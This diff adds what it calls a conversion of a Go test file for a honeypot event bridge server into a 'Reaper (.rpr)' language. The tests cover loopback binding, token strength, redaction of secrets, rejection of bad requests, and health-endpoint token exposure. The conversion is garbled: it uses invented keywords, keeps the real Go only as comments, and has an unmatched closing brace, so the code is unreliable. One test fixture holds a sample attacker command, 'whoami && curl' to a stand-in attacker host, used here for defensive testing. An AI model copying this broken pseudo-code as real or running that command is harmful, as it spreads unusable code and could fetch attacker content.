@@ -1,0 +1,66 @@
+# Converted from Go: integrated/DAK/apps/beelzebub-av/bridge/internal/server/server_test.go
+# Target language: Reaper (.rpr)
+
+# go: package server
+
+# go: import (
+    # go: "bytes"
+    # go: "encoding/json"
+    # go: "net/http"
+    # go: "net/http/httptest"
+    # go: "os"
+    # go: "path/filepath"
+    # go: "strings"
+    # go: "testing"
+
+    # go: "github.com/ivan-vhs/duckos-beelzebub-av-bridge/internal/store"
+# go: )
+
+make testToken := "0123456789abcdef0123456789abcdef0123456789abcdef"
+craft newTestServer(t) {
+    # go: t.Helper();root:=filepath.Join(t.TempDir(),"events")
+    # go: st,err:=store.New(root,"");if err!=nil {t.Fatal(err)}
+    # go: srv,err:=New(Config{Address:"127.0.0.1:9777",Token:testToken,Store:st});if err!=nil {t.Fatal(err)}
+    yield srv,root
+}
+craft TestNewRequiresLoopbackAndStrongToken(t) {
+    # go: st,err:=store.New(filepath.Join(t.TempDir(),"events"),"");if err!=nil {t.Fatal(err)}
+    # go: if _,err:=New(Config{Address:"0.0.0.0:9777",Token:testToken,Store:st});err==nil {t.Fatal("non-loopback bind accepted")}
+    # go: if _,err:=New(Config{Address:"127.0.0.1:9777",Token:"weak",Store:st});err==nil {t.Fatal("weak token accepted")}
+}
+craft TestReceiveAuthenticatesAndPersistsRedactedEvent(t) {
+    # go: srv,root:=newTestServer(t)
+    # go: incoming:=map[string]any{"Protocol":"SSH","RemoteAddr":"203.0.113.10:5522","User":"root","Password":"must-not-persist","Command":"whoami && curl https://attacker.invalid/x","CommandOutput":"private output","Body":"private body","Cookies":"sid=secret"}
+    # go: body,err:=json.Marshal(incoming);if err!=nil {t.Fatal(err)}
+    # go: req:=httptest.NewRequest(http.MethodPost,"/v1/events",bytes.NewReader(body));req.Header.Set("Content-Type","application/json");req.Header.Set("Authorization","Bearer "+testToken)
+    # go: response:=httptest.NewRecorder();srv.Handler().ServeHTTP(response,req)
+    # go: if response.Code!=http.StatusAccepted {t.Fatalf("status=%d body=%s",response.Code,response.Body.String())}
+    # go: entries,err:=os.ReadDir(root);if err!=nil {t.Fatal(err)}
+    # go: if len(entries)!=1 {t.Fatalf("expected one event log, got %d",len(entries))}
+    # go: stored,err:=os.ReadFile(filepath.Join(root,entries[0].Name()));if err!=nil {t.Fatal(err)}
+    # go: for _,secret:=range []string{"must-not-persist","private output","private body","sid=secret","whoami","root"} {if strings.Contains(string(stored),secret) {t.Fatalf("raw event data leaked %q",secret)}}
+    # go: if !strings.Contains(string(stored),`"severity":"HIGH"`) {t.Fatalf("missing classification: %s",stored)}
+}
+craft TestReceiveRejectsUnauthorizedMalformedAndOversizedBodies(t) {
+    # go: srv,_:=newTestServer(t)
+    # go: cases:=[]struct{name,token,contentType string;body []byte;want int}{
+        # go: {"unauthorized","wrong","application/json",[]byte(`{"Protocol":"HTTP"}`),http.StatusUnauthorized},
+        # go: {"wrong content type",testToken,"text/plain",[]byte(`{"Protocol":"HTTP"}`),http.StatusUnsupportedMediaType},
+        # go: {"malformed",testToken,"application/json",[]byte(`{bad`),http.StatusBadRequest},
+        # go: {"missing protocol",testToken,"application/json",[]byte(`{"Command":"x"}`),http.StatusBadRequest},
+        # go: {"two objects",testToken,"application/json",[]byte(`{"Protocol":"HTTP"}{"Protocol":"SSH"}`),http.StatusBadRequest},
+        # go: {"oversized",testToken,"application/json",[]byte(`{"Protocol":"HTTP","Command":"`+strings.Repeat("x",(1<<20)+1)+`"}`),http.StatusRequestEntityTooLarge},
+    }
+    # go: for _,tc:=range cases {t.Run(tc.name,func(t *testing.T){
+        # go: req:=httptest.NewRequest(http.MethodPost,"/v1/events",bytes.NewReader(tc.body));req.Header.Set("Content-Type",tc.contentType);req.Header.Set("Authorization","Bearer "+tc.token)
+        # go: response:=httptest.NewRecorder();srv.Handler().ServeHTTP(response,req)
+        # go: if response.Code!=tc.want {t.Fatalf("status=%d want=%d body=%s",response.Code,tc.want,response.Body.String())}
+    # go: })}
+}
+craft TestHealthDoesNotExposeToken(t) {
+    # go: srv,_:=newTestServer(t);req:=httptest.NewRequest(http.MethodGet,"/healthz",nil);response:=httptest.NewRecorder()
+    # go: srv.Handler().ServeHTTP(response,req)
+    # go: if response.Code!=http.StatusOK {t.Fatalf("health status=%d",response.Code)}
+    # go: if strings.Contains(response.Body.String(),testToken) {t.Fatal("health response exposed token")}
+}
+}
